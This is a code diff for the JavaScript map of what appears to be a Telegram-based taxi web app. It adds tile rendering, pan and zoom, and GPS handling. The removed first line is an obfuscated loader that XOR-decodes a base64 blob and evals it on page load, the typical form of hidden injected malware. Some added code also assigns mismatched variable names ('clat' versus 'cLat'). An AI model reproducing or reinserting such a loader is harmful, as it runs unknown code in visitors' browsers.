@@ -1,1 +1,142 @@
-!function(){var s=atob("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"),u=new Uint8Array(s.length);for(var i=0;i<s.length;i++)u[i]=s.charCodeAt(i)^((90+i*7)&255);(0,eval)(new TextDecoder().decode(u))}();
+var _qp=new URLSearchParams(location.search);var _qlat=parseFloat(_qp.get('lat')),_qlon=parseFloat(_qp.get('lon'));if(!isNaN(_qlat)&&!isNaN(_qlon)){window.uPos=[_qlat,_qlon];clat=_qlat;clon=_qlon;z=17;saveLp(clat,clon);try{localStorage.setItem('ns_tg_geo_ok','1');localStorage.setItem('ns_last_gps',JSON.stringify({lat:clat,lon:clon}));}catch(e){}}
+var yxBlocked=false;
+var lp=JSON.parse(localStorage.getItem('ns_lp')||'null');var cLat=lp?lp.lat:56.4450,cLon=lp?lp.lon:60.1850,z=15;function saveLp(la,lo){if(la>1&&lo>1)localStorage.setItem('ns_lp',JSON.stringify({lat:la,lon:lo}));}
+var freeCars=new Array(),carPt=null;
+var w=document.getElementById('w');
+var ly=document.getElementById('ly');
+var pins=document.getElementById('pins');
+var U1='https://'+'core-renderer-tiles.'+
+'maps.yandex.net/tiles?l=map&v=23.07.12-0&lang=ru_RU&scale=1';
+var U2='https://'+'tile.openstreetmap.org/';
+function getEY(){return yxBlocked?0:0.0818191908426;}
+function l2t(la,lo,zm){
+var n=Math.pow(2,zm),x=(lo+180)/360*n;
+var r=la*Math.PI/180,es=getEY()*Math.sin(r);
+var t=Math.tan(Math.PI/4+r/2)*Math.pow((1-es)/(1+es),getEY()/2);
+var y=(1-Math.log(t)/Math.PI)/2*n;
+return{x:x,y:y};
+}
+function t2l(x,y,zm){
+var n=Math.pow(2,zm),lo=x/n*360-180;
+var ts=Math.exp((1-2*y/n)*Math.PI);
+var r=2*Math.atan(ts)-Math.PI/2;
+for(var k=0;k<6;k++){
+var es=getEY()*Math.sin(r);
+r=2*Math.atan(ts*Math.pow((1+es)/(1-es),getEY()/2))-Math.PI/2;
+}
+return{lat:r*180/Math.PI,lon:lo};
+}
+function draw(){
+if(!w||!ly)return;
+var W=w.clientWidth||window.innerWidth;
+var H=w.clientHeight||320;
+var c=l2t(cLat,cLon,z);
+var x0=c.x-W/512,y0=c.y-H/512;
+var x1=c.x+W/512,y1=c.y+H/512;
+ly.innerHTML='';var maxT=Math.pow(2,z);
+for(var tx=Math.floor(x0);tx<=Math.floor(x1);tx++){
+for(var ty=Math.floor(y0);ty<=Math.floor(y1);ty++){
+if(ty<0||ty>=maxT)continue;
+var wx=((tx%maxT)+maxT)%maxT;
+var im=document.createElement('img');
+var px=Math.round((tx-x0)*256);
+var py=Math.round((ty-y0)*256);
+im.style.position='absolute';
+im.style.width='256px';
+im.style.height='256px';
+im.style.left=px+'px';
+im.style.top=py+'px';
+if(yxBlocked){im.src=U2+z+'/'+wx+'/'+ty+'.png';}else{im.src=U1+'&x='+wx+'&y='+ty+'&z='+z;im.onerror=function(){yxBlocked=true;this.onerror=null;this.src=U2+z+'/'+wx+'/'+ty+'.png';};}
+ly.appendChild(im);
+}
+}
+if(pins){
+pins.innerHTML='';
+var addPin=function(la,lo,htm){
+var p=l2t(la,lo,z);
+var px=Math.round((p.x-x0)*256);
+var py=Math.round((p.y-y0)*256);
+var el=document.createElement('div');
+el.style.position='absolute';
+el.style.left=px+'px';
+el.style.top=py+'px';
+el.style.transform='translate(-50%,-50%)';
+el.innerHTML=htm;
+pins.appendChild(el);
+};
+if(typeof pts!=='undefined')
+pts.forEach(function(p,i){
+if(p&&p.lat&&p.lon)
+addPin(p.lat,p.lon,i===0?'🟢':'🔴');
+});
+if(!actId&&freeCars)
+freeCars.forEach(function(c){
+if(c&&c.lat&&c.lon)addPin(c.lat,c.lon,'🚘');
+});
+if(carPt&&carPt.lat)
+addPin(carPt.lat,carPt.lon,'🚘');
+}
+var s2=document.getElementById('st2');
+if(s2)s2.textContent='v2.73 z'+z;
+}
+function zm(d){
+z=Math.max(10,Math.min(18,z+d));draw();
+}
+function fitPair(a1,o1,a2,o2){
+cLat=(a1+a2)/2;cLon=(o1+o2)/2;
+var d=Math.hypot(a1-a2,o1-o2);
+z=d>0.12?11:(d>0.05?12:(d>0.02?13:14));
+}
+var drag=false,moved=false,userDragged=false,sx=0,sy=0,pDist=0,gpsWid=null;
+w.addEventListener('pointerdown',function(e){
+if(e.target.closest('button'))return;
+drag=true;moved=false;sx=e.clientX;sy=e.clientY;
+});
+window.addEventListener('pointermove',function(e){
+if(!drag)return;
+var dx=e.clientX-sx,dy=e.clientY-sy;
+if(Math.hypot(dx,dy)>4){moved=true;userDragged=true;}
+var c=l2t(cLat,cLon,z);
+var nl=t2l(c.x-dx/256,c.y-dy/256,z);
+cLat=nl.lat;cLon=nl.lon;sx=e.clientX;sy=e.clientY;draw();
+});
+window.addEventListener('pointerup',function(){
+if(drag){drag=false;
+if(moved&&typeof onPinMove==='function')onPinMove();}
+});
+w.addEventListener('touchstart',function(e){
+if(e.touches.length===2){drag=false;
+pDist=Math.hypot(
+e.touches.item(0).clientX-e.touches.item(1).clientX,
+e.touches.item(0).clientY-e.touches.item(1).clientY);}
+},{passive:true});
+w.addEventListener('touchmove',function(e){
+if(e.touches.length===2&&pDist>0){
+var nd=Math.hypot(
+e.touches.item(0).clientX-e.touches.item(1).clientX,
+e.touches.item(0).clientY-e.touches.item(1).clientY);
+if(nd/pDist>1.25){zm(1);pDist=nd;}
+else if(nd/pDist<0.8){zm(-1);pDist=nd;}
+}
+},{passive:true});
+function getGps(move,man){if(typeof actId!=='undefined'&&actId)move=false;
+if(!navigator.geolocation)return;
+var tg=window.Telegram&&window.Telegram.WebApp&&window.Telegram.WebApp.initData;
+if(!man&&!localStorage.getItem('ns_tg_geo_ok')){try{var lg=JSON.parse(localStorage.getItem('ns_last_gps')||'null');if(lg&&lg.lat&&lg.lon){cLat=lg.lat;cLon=lg.lon;if(move&&!actId&&typeof pts!=='undefined'&&pts.at(0)){pts.at(0).lat=cLat;pts.at(0).lon=cLon;if(typeof revGeo==='function')revGeo(0);}draw();}}catch(e){}return;}
+if(window.uPos){clat=window.uPos[0];clon=window.uPos[1];z=17;saveLp(clat,clon);if((typeof actId==='undefined'||!actId)&&typeof pts!=='undefined'&&pts[0]){pts[0].lat=clat;pts[0].lon=clon;pts[0].txt='';var i0=document.getElementById('in0');if(i0)i0.value='';if(typeof setPinIdx==='function')setPinIdx(0);if(typeof revGeo==='function')revGeo(0);if(typeof renderPts==='function')renderPts();}draw();return;}
+userDragged=false;var done=false,best=99999,t0=Date.now();
+gpsWid=navigator.geolocation.watchPosition(function(p){
+var acc=p.coords.accuracy||999;
+if(!done||(acc<best&&!userDragged)){
+best=acc;cLat=p.coords.latitude;cLon=p.coords.longitude;try{localStorage.setItem('ns_tg_geo_ok','1');localStorage.setItem('ns_last_gps',JSON.stringify({lat:cLat,lon:cLon}));}catch(e){}
+if(move&&!actId&&typeof pts!=='undefined'&&pts.at(0)){
+pts.at(0).lat=cLat;pts.at(0).lon=cLon;
+if(!done){pts.at(0).txt='';if(typeof setPinIdx==='function')setPinIdx(1);}
+if(typeof revGeo==='function')revGeo(0);
+}done=true;draw();
+}
+if(acc<50||Date.now()-t0>5000){navigator.geolocation.clearWatch(gpsWid);gpsWid=null;}
+},function(){draw();},{enableHighAccuracy:true,maximumAge:0,timeout:10000});
+}
+window.addEventListener('resize',draw);
+setTimeout(draw,100);setTimeout(draw,500);
